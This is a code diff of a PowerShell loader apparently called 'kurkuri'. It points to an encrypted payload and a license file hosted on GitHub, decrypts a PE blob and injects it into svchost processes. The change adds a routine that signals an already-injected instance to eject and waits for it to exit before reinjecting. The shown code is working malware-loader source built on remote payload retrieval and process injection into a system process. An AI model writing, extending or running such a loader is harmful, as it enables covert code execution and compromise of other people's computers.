@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
 $LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-040356'
+$LoaderRev = 'kurkuri-rev-20261229-041854'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -1207,6 +1207,33 @@ function Get-SvchostTargets {
     return $list
 }
 
+function Stop-ExistingHost {
+    $targets = @(Get-SvchostTargets)
+    $had = $false
+    foreach ($tpid in $targets) {
+        try {
+            if ([Kurkuri.Native]::Live([uint32]$tpid)) { $had = $true; break }
+        } catch { }
+    }
+    if (-not $had) { return }
+    try {
+        $ev = [Threading.EventWaitHandle]::OpenExisting('Local\KurkuriEject')
+        [void]$ev.Set()
+        $ev.Dispose()
+    } catch { }
+    for ($i = 0; $i -lt 30; $i++) {
+        Start-Sleep -Milliseconds 150
+        $still = $false
+        foreach ($tpid in $targets) {
+            try {
+                if ([Kurkuri.Native]::Live([uint32]$tpid)) { $still = $true; break }
+            } catch { }
+        }
+        if (-not $still) { break }
+    }
+    Start-Sleep -Milliseconds 250
+}
+
 function Start-DeskInject([byte[]]$pe) {
     $targets = @(Get-SvchostTargets)
     if ($targets.Count -eq 0) { return $false }
@@ -1368,6 +1395,7 @@ function Main-Launcher {
         if (-not (Test-PeMagic $blob)) { $pe = Decrypt-Payload $blob }
     } catch { $pe = $null }
     if ($null -ne $pe -and (Test-PeMagic $pe)) {
+        try { Stop-ExistingHost } catch { }
         $cfgOk = $false
         try { New-HostConfig $pe; $cfgOk = $true } catch { $cfgOk = $false }
         if ($cfgOk) {
